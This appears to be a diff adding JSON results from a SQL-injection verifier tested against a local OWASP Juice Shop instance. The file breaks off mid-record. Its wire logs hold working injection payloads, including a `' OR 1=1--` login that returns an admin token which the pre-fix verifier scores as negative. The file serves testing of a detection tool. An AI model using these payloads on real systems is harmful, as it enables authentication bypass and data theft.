@@ -1,0 +1,1499 @@
+{
+  "schema_version": 1,
+  "target": "http://127.0.0.1:3000",
+  "image_digest": "bkimminich/juice-shop@sha256:adaf6a6ca50f772dff7d2fe56972c659e81a61e0dbbe607c2b39fefd436e6153",
+  "verifier_sha256_pre_fix": "4320cee6cfec336929f0b2e4412d8cb858797cdeec3e1c0a29003e6c96828182",
+  "verifier_sha256_post_fix": "04416053a93f4084d6418fa5552fa924b168681a3c831b31d8c97860ae0295bf",
+  "soundness_suite_pre_fix_metrics": {
+    "total": 18,
+    "tp": 3,
+    "fn": 7,
+    "fp": 0,
+    "tn": 8,
+    "unresolved_vuln": 0,
+    "unresolved_safe": 0,
+    "false_negative_as_safe": 7,
+    "ast_mutable_stamped_negative": 3,
+    "missing_unresolved_reason": 0
+  },
+  "soundness_suite_post_fix_metrics": {
+    "total": 20,
+    "tp": 10,
+    "fn": 1,
+    "fp": 0,
+    "tn": 7,
+    "unresolved_vuln": 1,
+    "unresolved_safe": 2,
+    "false_negative_as_safe": 0,
+    "ast_mutable_stamped_negative": 0,
+    "missing_unresolved_reason": 0
+  },
+  "juiceshop_pre_fix_wire": {
+    "js-search-mutated": {
+      "status": "negative",
+      "block_layer": "parameterized",
+      "reason": "boolean true/false probes produced identical responses; parameter appears parameterized/cast",
+      "layer": "L2_diff",
+      "canary": "sqli_probe_2a28b61c",
+      "raw_evidence": "SQLi deterministic boolean differential verification\ncanary: sqli_probe_2a28b61c\ncontrol: GET http://127.0.0.1:3000/rest/products/search?q=apple%25 -> HTTP 200, len=1617\ntrue[string]: GET http://127.0.0.1:3000/rest/products/search?q=apple%25%27+AND+%271%27%3D%271 -> HTTP 200, len=30\nfalse[string]: GET http://127.0.0.1:3000/rest/products/search?q=apple%25%27+AND+%271%27%3D%272 -> HTTP 200, len=30\ntrue[string_comment]: GET http://127.0.0.1:3000/rest/products/search?q=apple%25%27+AND+%271%27%3D%271%27-- -> HTTP 500, len=942\nfalse[string_comment]: GET http://127.0.0.1:3000/rest/products/search?q=apple%25%27+AND+%271%27%3D%272%27-- -> HTTP 500, len=942\nverdict: negative (boolean true/false probes produced identical responses; parameter appears parameterized/cast)",
+      "wire": [
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/products/search?q=apple%25",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 200,
+          "response_len": 1617,
+          "response_snippet": "{\"status\":\"success\",\"data\":[{\"id\":1,\"name\":\"Apple Juice (1000ml)\",\"description\":\"The all-time classic.\",\"price\":1.99,\"deluxePrice\":0.99,\"image\":\"apple_juice.jpg\",\"alternateImages\":[{\"file\":\"apple_juice-1x.avif\",\"format\":\"image/avif\",\"density\":\"1x\"},{\"file\":\"apple_juice-2x.avif\",\"format\":\"image/avif\""
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/products/search?q=apple%25",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 200,
+          "response_len": 1617,
+          "response_snippet": "{\"status\":\"success\",\"data\":[{\"id\":1,\"name\":\"Apple Juice (1000ml)\",\"description\":\"The all-time classic.\",\"price\":1.99,\"deluxePrice\":0.99,\"image\":\"apple_juice.jpg\",\"alternateImages\":[{\"file\":\"apple_juice-1x.avif\",\"format\":\"image/avif\",\"density\":\"1x\"},{\"file\":\"apple_juice-2x.avif\",\"format\":\"image/avif\""
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/products/search?q=apple%25%27+AND+%271%27%3D%271",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/products/search?q=apple%25%27+AND+%271%27%3D%272",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/products/search?q=apple%25%27+AND+%271%27%3D%271%27--",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 500,
+          "response_len": 942,
+          "response_snippet": "<html>\n  <head>\n    <meta charset='utf-8'> \n    <title>Error: SQLITE_ERROR: incomplete input</title>\n    <style>* {\n  margin: 0;\n  padding: 0;\n  outline: 0;\n}\n\nbody {\n  padding: 80px 100px;\n  font: 13px \"Helvetica Neue\", \"Lucida Grande\", \"Arial\";\n  background: #ECE9E9 -webkit-gradient(linear, 0% 0%,"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/products/search?q=apple%25%27+AND+%271%27%3D%272%27--",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 500,
+          "response_len": 942,
+          "response_snippet": "<html>\n  <head>\n    <meta charset='utf-8'> \n    <title>Error: SQLITE_ERROR: incomplete input</title>\n    <style>* {\n  margin: 0;\n  padding: 0;\n  outline: 0;\n}\n\nbody {\n  padding: 80px 100px;\n  font: 13px \"Helvetica Neue\", \"Lucida Grande\", \"Arial\";\n  background: #ECE9E9 -webkit-gradient(linear, 0% 0%,"
+        }
+      ]
+    },
+    "js-search-clean": {
+      "status": "negative",
+      "block_layer": "parameterized",
+      "reason": "boolean true/false probes produced identical responses; parameter appears parameterized/cast",
+      "layer": "L2_diff",
+      "canary": "sqli_probe_0d2fe063",
+      "raw_evidence": "SQLi deterministic boolean differential verification\ncanary: sqli_probe_0d2fe063\ncontrol: GET http://127.0.0.1:3000/rest/products/search?q=apple -> HTTP 200, len=1617\ntrue[string]: GET http://127.0.0.1:3000/rest/products/search?q=apple%27+AND+%271%27%3D%271 -> HTTP 200, len=30\nfalse[string]: GET http://127.0.0.1:3000/rest/products/search?q=apple%27+AND+%271%27%3D%272 -> HTTP 200, len=30\ntrue[string_comment]: GET http://127.0.0.1:3000/rest/products/search?q=apple%27+AND+%271%27%3D%271%27-- -> HTTP 500, len=942\nfalse[string_comment]: GET http://127.0.0.1:3000/rest/products/search?q=apple%27+AND+%271%27%3D%272%27-- -> HTTP 500, len=942\nverdict: negative (boolean true/false probes produced identical responses; parameter appears parameterized/cast)",
+      "wire": [
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/products/search?q=apple",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 200,
+          "response_len": 1617,
+          "response_snippet": "{\"status\":\"success\",\"data\":[{\"id\":1,\"name\":\"Apple Juice (1000ml)\",\"description\":\"The all-time classic.\",\"price\":1.99,\"deluxePrice\":0.99,\"image\":\"apple_juice.jpg\",\"alternateImages\":[{\"file\":\"apple_juice-1x.avif\",\"format\":\"image/avif\",\"density\":\"1x\"},{\"file\":\"apple_juice-2x.avif\",\"format\":\"image/avif\""
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/products/search?q=apple",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 200,
+          "response_len": 1617,
+          "response_snippet": "{\"status\":\"success\",\"data\":[{\"id\":1,\"name\":\"Apple Juice (1000ml)\",\"description\":\"The all-time classic.\",\"price\":1.99,\"deluxePrice\":0.99,\"image\":\"apple_juice.jpg\",\"alternateImages\":[{\"file\":\"apple_juice-1x.avif\",\"format\":\"image/avif\",\"density\":\"1x\"},{\"file\":\"apple_juice-2x.avif\",\"format\":\"image/avif\""
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/products/search?q=apple%27+AND+%271%27%3D%271",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/products/search?q=apple%27+AND+%271%27%3D%272",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/products/search?q=apple%27+AND+%271%27%3D%271%27--",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 500,
+          "response_len": 942,
+          "response_snippet": "<html>\n  <head>\n    <meta charset='utf-8'> \n    <title>Error: SQLITE_ERROR: incomplete input</title>\n    <style>* {\n  margin: 0;\n  padding: 0;\n  outline: 0;\n}\n\nbody {\n  padding: 80px 100px;\n  font: 13px \"Helvetica Neue\", \"Lucida Grande\", \"Arial\";\n  background: #ECE9E9 -webkit-gradient(linear, 0% 0%,"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/products/search?q=apple%27+AND+%271%27%3D%272%27--",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 500,
+          "response_len": 942,
+          "response_snippet": "<html>\n  <head>\n    <meta charset='utf-8'> \n    <title>Error: SQLITE_ERROR: incomplete input</title>\n    <style>* {\n  margin: 0;\n  padding: 0;\n  outline: 0;\n}\n\nbody {\n  padding: 80px 100px;\n  font: 13px \"Helvetica Neue\", \"Lucida Grande\", \"Arial\";\n  background: #ECE9E9 -webkit-gradient(linear, 0% 0%,"
+        }
+      ]
+    },
+    "js-login-mutated": {
+      "status": "negative",
+      "block_layer": "parameterized",
+      "reason": "boolean true/false probes produced identical responses; parameter appears parameterized/cast",
+      "layer": "L2_diff",
+      "canary": "sqli_probe_9db07695",
+      "raw_evidence": "SQLi deterministic boolean differential verification\ncanary: sqli_probe_9db07695\ncontrol: POST http://127.0.0.1:3000/rest/user/login -> HTTP 200, len=784\ntrue[string]: POST http://127.0.0.1:3000/rest/user/login -> HTTP 200, len=784\nfalse[string]: POST http://127.0.0.1:3000/rest/user/login -> HTTP 200, len=784\ntrue[string_comment]: POST http://127.0.0.1:3000/rest/user/login -> HTTP 200, len=784\nfalse[string_comment]: POST http://127.0.0.1:3000/rest/user/login -> HTTP 200, len=784\nverdict: negative (boolean true/false probes produced identical responses; parameter appears parameterized/cast)",
+      "wire": [
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:3000/rest/user/login",
+          "request_body": "{\"email\":\"' OR 1=1--\",\"password\":\"x\"}",
+          "request_headers": {
+            "X-POC-Actor": "hunter",
+            "Content-Type": "application/json"
+          },
+          "status": 200,
+          "response_len": 784,
+          "response_snippet": "{\"authentication\":{\"token\":\"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIiwiZGVsdXhlVG9rZW4iOiIiLCJsYXN0TG9naW5JcCI6IiIsInByb2ZpbGVJbWFnZSI6ImFzc2V0cy9"
+        },
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:3000/rest/user/login",
+          "request_body": "{\"email\":\"' OR 1=1--\",\"password\":\"x\"}",
+          "request_headers": {
+            "X-POC-Actor": "hunter",
+            "Content-Type": "application/json"
+          },
+          "status": 200,
+          "response_len": 784,
+          "response_snippet": "{\"authentication\":{\"token\":\"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIiwiZGVsdXhlVG9rZW4iOiIiLCJsYXN0TG9naW5JcCI6IiIsInByb2ZpbGVJbWFnZSI6ImFzc2V0cy9"
+        },
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:3000/rest/user/login",
+          "request_body": "{\"email\":\"' OR 1=1--' AND '1'='1\",\"password\":\"x\"}",
+          "request_headers": {
+            "X-POC-Actor": "hunter",
+            "Content-Type": "application/json"
+          },
+          "status": 200,
+          "response_len": 784,
+          "response_snippet": "{\"authentication\":{\"token\":\"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIiwiZGVsdXhlVG9rZW4iOiIiLCJsYXN0TG9naW5JcCI6IiIsInByb2ZpbGVJbWFnZSI6ImFzc2V0cy9"
+        },
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:3000/rest/user/login",
+          "request_body": "{\"email\":\"' OR 1=1--' AND '1'='2\",\"password\":\"x\"}",
+          "request_headers": {
+            "X-POC-Actor": "hunter",
+            "Content-Type": "application/json"
+          },
+          "status": 200,
+          "response_len": 784,
+          "response_snippet": "{\"authentication\":{\"token\":\"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIiwiZGVsdXhlVG9rZW4iOiIiLCJsYXN0TG9naW5JcCI6IiIsInByb2ZpbGVJbWFnZSI6ImFzc2V0cy9"
+        },
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:3000/rest/user/login",
+          "request_body": "{\"email\":\"' OR 1=1--' AND '1'='1'--\",\"password\":\"x\"}",
+          "request_headers": {
+            "X-POC-Actor": "hunter",
+            "Content-Type": "application/json"
+          },
+          "status": 200,
+          "response_len": 784,
+          "response_snippet": "{\"authentication\":{\"token\":\"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIiwiZGVsdXhlVG9rZW4iOiIiLCJsYXN0TG9naW5JcCI6IiIsInByb2ZpbGVJbWFnZSI6ImFzc2V0cy9"
+        },
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:3000/rest/user/login",
+          "request_body": "{\"email\":\"' OR 1=1--' AND '1'='2'--\",\"password\":\"x\"}",
+          "request_headers": {
+            "X-POC-Actor": "hunter",
+            "Content-Type": "application/json"
+          },
+          "status": 200,
+          "response_len": 784,
+          "response_snippet": "{\"authentication\":{\"token\":\"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIiwiZGVsdXhlVG9rZW4iOiIiLCJsYXN0TG9naW5JcCI6IiIsInByb2ZpbGVJbWFnZSI6ImFzc2V0cy9"
+        }
+      ]
+    },
+    "js-login-clean": {
+      "status": "negative",
+      "block_layer": "parameterized",
+      "reason": "boolean true/false probes produced identical responses; parameter appears parameterized/cast",
+      "layer": "L2_diff",
+      "canary": "sqli_probe_b8dbd771",
+      "raw_evidence": "SQLi deterministic boolean differential verification\ncanary: sqli_probe_b8dbd771\ncontrol: POST http://127.0.0.1:3000/rest/user/login -> HTTP 401, len=26\ntrue[string]: POST http://127.0.0.1:3000/rest/user/login -> HTTP 401, len=26\nfalse[string]: POST http://127.0.0.1:3000/rest/user/login -> HTTP 401, len=26\ntrue[string_comment]: POST http://127.0.0.1:3000/rest/user/login -> HTTP 401, len=26\nfalse[string_comment]: POST http://127.0.0.1:3000/rest/user/login -> HTTP 401, len=26\nverdict: negative (boolean true/false probes produced identical responses; parameter appears parameterized/cast)",
+      "wire": [
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:3000/rest/user/login",
+          "request_body": "{\"email\":\"nosuchuser@example.org\",\"password\":\"x\"}",
+          "request_headers": {
+            "X-POC-Actor": "hunter",
+            "Content-Type": "application/json"
+          },
+          "status": 401,
+          "response_len": 26,
+          "response_snippet": "Invalid email or password."
+        },
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:3000/rest/user/login",
+          "request_body": "{\"email\":\"nosuchuser@example.org\",\"password\":\"x\"}",
+          "request_headers": {
+            "X-POC-Actor": "hunter",
+            "Content-Type": "application/json"
+          },
+          "status": 401,
+          "response_len": 26,
+          "response_snippet": "Invalid email or password."
+        },
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:3000/rest/user/login",
+          "request_body": "{\"email\":\"nosuchuser@example.org' AND '1'='1\",\"password\":\"x\"}",
+          "request_headers": {
+            "X-POC-Actor": "hunter",
+            "Content-Type": "application/json"
+          },
+          "status": 401,
+          "response_len": 26,
+          "response_snippet": "Invalid email or password."
+        },
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:3000/rest/user/login",
+          "request_body": "{\"email\":\"nosuchuser@example.org' AND '1'='2\",\"password\":\"x\"}",
+          "request_headers": {
+            "X-POC-Actor": "hunter",
+            "Content-Type": "application/json"
+          },
+          "status": 401,
+          "response_len": 26,
+          "response_snippet": "Invalid email or password."
+        },
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:3000/rest/user/login",
+          "request_body": "{\"email\":\"nosuchuser@example.org' AND '1'='1'--\",\"password\":\"x\"}",
+          "request_headers": {
+            "X-POC-Actor": "hunter",
+            "Content-Type": "application/json"
+          },
+          "status": 401,
+          "response_len": 26,
+          "response_snippet": "Invalid email or password."
+        },
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:3000/rest/user/login",
+          "request_body": "{\"email\":\"nosuchuser@example.org' AND '1'='2'--\",\"password\":\"x\"}",
+          "request_headers": {
+            "X-POC-Actor": "hunter",
+            "Content-Type": "application/json"
+          },
+          "status": 401,
+          "response_len": 26,
+          "response_snippet": "Invalid email or password."
+        }
+      ]
+    },
+    "js-challenges-safe-mutated": {
+      "status": "negative",
+      "block_layer": "parameterized",
+      "reason": "boolean true/false probes produced identical responses; parameter appears parameterized/cast",
+      "layer": "L2_diff",
+      "canary": "sqli_probe_07b41b53",
+      "raw_evidence": "SQLi deterministic boolean differential verification\ncanary: sqli_probe_07b41b53\ncontrol: GET http://127.0.0.1:3000/api/Challenges/?name=Score+Board -> HTTP 200, len=476\ntrue[string]: GET http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27+AND+%271%27%3D%271 -> HTTP 200, len=30\nfalse[string]: GET http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27+AND+%271%27%3D%272 -> HTTP 200, len=30\ntrue[string_comment]: GET http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27+AND+%271%27%3D%271%27-- -> HTTP 200, len=30\nfalse[string_comment]: GET http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27+AND+%271%27%3D%272%27-- -> HTTP 200, len=30\nverdict: negative (boolean true/false probes produced identical responses; parameter appears parameterized/cast)",
+      "wire": [
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Challenges/?name=Score+Board",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 200,
+          "response_len": 476,
+          "response_snippet": "{\"status\":\"success\",\"data\":[{\"id\":75,\"key\":\"scoreBoardChallenge\",\"name\":\"Score Board\",\"category\":\"Miscellaneous\",\"tags\":\"Tutorial,Code Analysis,With Coding Challenge\",\"description\":\"Find the carefully hidden 'Score Board' page.\",\"difficulty\":1,\"mitigationUrl\":null,\"solved\":false,\"disabledEnv\":null,\""
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Challenges/?name=Score+Board",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 200,
+          "response_len": 476,
+          "response_snippet": "{\"status\":\"success\",\"data\":[{\"id\":75,\"key\":\"scoreBoardChallenge\",\"name\":\"Score Board\",\"category\":\"Miscellaneous\",\"tags\":\"Tutorial,Code Analysis,With Coding Challenge\",\"description\":\"Find the carefully hidden 'Score Board' page.\",\"difficulty\":1,\"mitigationUrl\":null,\"solved\":false,\"disabledEnv\":null,\""
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27+AND+%271%27%3D%271",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27+AND+%271%27%3D%272",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27+AND+%271%27%3D%271%27--",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27+AND+%271%27%3D%272%27--",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        }
+      ]
+    },
+    "js-challenges-safe-clean": {
+      "status": "negative",
+      "block_layer": "parameterized",
+      "reason": "boolean true/false probes produced identical responses; parameter appears parameterized/cast",
+      "layer": "L2_diff",
+      "canary": "sqli_probe_e2719f37",
+      "raw_evidence": "SQLi deterministic boolean differential verification\ncanary: sqli_probe_e2719f37\ncontrol: GET http://127.0.0.1:3000/api/Challenges/?name=Score+Board -> HTTP 200, len=476\ntrue[string]: GET http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27+AND+%271%27%3D%271 -> HTTP 200, len=30\nfalse[string]: GET http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27+AND+%271%27%3D%272 -> HTTP 200, len=30\ntrue[string_comment]: GET http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27+AND+%271%27%3D%271%27-- -> HTTP 200, len=30\nfalse[string_comment]: GET http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27+AND+%271%27%3D%272%27-- -> HTTP 200, len=30\nverdict: negative (boolean true/false probes produced identical responses; parameter appears parameterized/cast)",
+      "wire": [
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Challenges/?name=Score+Board",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 200,
+          "response_len": 476,
+          "response_snippet": "{\"status\":\"success\",\"data\":[{\"id\":75,\"key\":\"scoreBoardChallenge\",\"name\":\"Score Board\",\"category\":\"Miscellaneous\",\"tags\":\"Tutorial,Code Analysis,With Coding Challenge\",\"description\":\"Find the carefully hidden 'Score Board' page.\",\"difficulty\":1,\"mitigationUrl\":null,\"solved\":false,\"disabledEnv\":null,\""
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Challenges/?name=Score+Board",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 200,
+          "response_len": 476,
+          "response_snippet": "{\"status\":\"success\",\"data\":[{\"id\":75,\"key\":\"scoreBoardChallenge\",\"name\":\"Score Board\",\"category\":\"Miscellaneous\",\"tags\":\"Tutorial,Code Analysis,With Coding Challenge\",\"description\":\"Find the carefully hidden 'Score Board' page.\",\"difficulty\":1,\"mitigationUrl\":null,\"solved\":false,\"disabledEnv\":null,\""
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27+AND+%271%27%3D%271",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27+AND+%271%27%3D%272",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27+AND+%271%27%3D%271%27--",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27+AND+%271%27%3D%272%27--",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        }
+      ]
+    },
+    "js-quantitys-safe-mutated": {
+      "status": "negative",
+      "block_layer": "parameterized",
+      "reason": "boolean true/false probes produced identical responses; parameter appears parameterized/cast",
+      "layer": "L2_diff",
+      "canary": "sqli_probe_f9151329",
+      "raw_evidence": "SQLi deterministic boolean differential verification\ncanary: sqli_probe_f9151329\ncontrol: GET http://127.0.0.1:3000/api/Quantitys/?id=1 -> HTTP 200, len=161\ntrue[numeric]: GET http://127.0.0.1:3000/api/Quantitys/?id=1+AND+1%3D1 -> HTTP 200, len=30\nfalse[numeric]: GET http://127.0.0.1:3000/api/Quantitys/?id=1+AND+1%3D2 -> HTTP 200, len=30\nverdict: negative (boolean true/false probes produced identical responses; parameter appears parameterized/cast)",
+      "wire": [
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Quantitys/?id=1",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 200,
+          "response_len": 161,
+          "response_snippet": "{\"status\":\"success\",\"data\":[{\"ProductId\":1,\"id\":1,\"quantity\":66,\"limitPerUser\":5,\"createdAt\":\"2026-12-27T04:12:15.451Z\",\"updatedAt\":\"2026-12-27T04:12:15.451Z\"}]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Quantitys/?id=1",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 200,
+          "response_len": 161,
+          "response_snippet": "{\"status\":\"success\",\"data\":[{\"ProductId\":1,\"id\":1,\"quantity\":66,\"limitPerUser\":5,\"createdAt\":\"2026-12-27T04:12:15.451Z\",\"updatedAt\":\"2026-12-27T04:12:15.451Z\"}]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Quantitys/?id=1+AND+1%3D1",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Quantitys/?id=1+AND+1%3D2",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        }
+      ]
+    },
+    "js-quantitys-safe-clean": {
+      "status": "negative",
+      "block_layer": "parameterized",
+      "reason": "boolean true/false probes produced identical responses; parameter appears parameterized/cast",
+      "layer": "L2_diff",
+      "canary": "sqli_probe_22935909",
+      "raw_evidence": "SQLi deterministic boolean differential verification\ncanary: sqli_probe_22935909\ncontrol: GET http://127.0.0.1:3000/api/Quantitys/?id=1 -> HTTP 200, len=161\ntrue[numeric]: GET http://127.0.0.1:3000/api/Quantitys/?id=1+AND+1%3D1 -> HTTP 200, len=30\nfalse[numeric]: GET http://127.0.0.1:3000/api/Quantitys/?id=1+AND+1%3D2 -> HTTP 200, len=30\nverdict: negative (boolean true/false probes produced identical responses; parameter appears parameterized/cast)",
+      "wire": [
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Quantitys/?id=1",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 200,
+          "response_len": 161,
+          "response_snippet": "{\"status\":\"success\",\"data\":[{\"ProductId\":1,\"id\":1,\"quantity\":66,\"limitPerUser\":5,\"createdAt\":\"2026-12-27T04:12:15.451Z\",\"updatedAt\":\"2026-12-27T04:12:15.451Z\"}]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Quantitys/?id=1",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 200,
+          "response_len": 161,
